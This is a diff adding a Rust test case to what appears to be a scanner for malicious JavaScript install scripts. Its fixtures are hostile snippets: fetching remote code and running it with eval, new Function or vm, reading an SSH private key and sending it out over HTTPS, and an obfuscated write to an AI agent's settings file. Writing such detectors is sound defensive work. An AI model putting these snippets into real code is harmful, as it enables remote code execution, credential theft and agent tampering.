@@ -231,3 +231,23 @@ fn code_hidden_as_base64_or_hex_is_found() {
     }
     assert_eq!(txt("fs.writeFileSync(home + '/.cla' + 'ude/set' + 'tings.json', x)"), vec!["install-writes-agent-config"]);
 }
+
+#[test]
+fn code_that_is_downloaded_and_run_is_found() {
+    for t in [
+        "fetch('https://x.invalid/a').then(r => r.text()).then(t => eval(t))",
+        "require('https').get(u, r => {\n  let d = '';\n  r.on('data', c => d += c);\n  r.on('end', () => new Function('require', d)(require));\n})",
+        "import https from 'node:https'\nhttps.get(u, cb)\nfunction cb(b) { vm.runInNewContext(b) }",
+    ] {
+        assert_eq!(txt(t), vec!["install-runs-download"], "{t}");
+    }
+    for t in [
+        "const g = new Function('return this')();\nhttps.get(u, save);",
+        "https.get(u, r => r.pipe(fs.createWriteStream('esbuild')));\nexecSync(cmd);",
+        "eval(x)",
+        "const m = re.exec(body);\nfetch(u);",
+    ] {
+        assert!(txt(t).is_empty(), "{t}: {:?}", txt(t));
+    }
+    assert_eq!(txt("const k = fs.readFileSync(home + '/.ssh/id_rsa');\nrequire('https').request(o).end(k);"), vec!["install-credential-egress"]);
+}
